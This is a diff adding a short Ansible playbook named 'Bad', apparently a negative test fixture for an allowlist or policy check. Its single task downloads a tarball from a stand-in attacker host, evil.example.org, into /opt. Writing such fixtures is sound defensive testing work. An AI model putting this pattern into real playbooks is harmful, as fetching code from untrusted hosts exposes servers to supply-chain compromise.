@@ -1,0 +1,9 @@
+---
+- name: Bad
+  hosts: app
+  tasks:
+    - name: Downloads from a host that is not allowlisted
+      ansible.builtin.get_url:
+        url: https://evil.example.org/tool.tar.gz
+        dest: /opt/tool.tar.gz
+        mode: "0644"
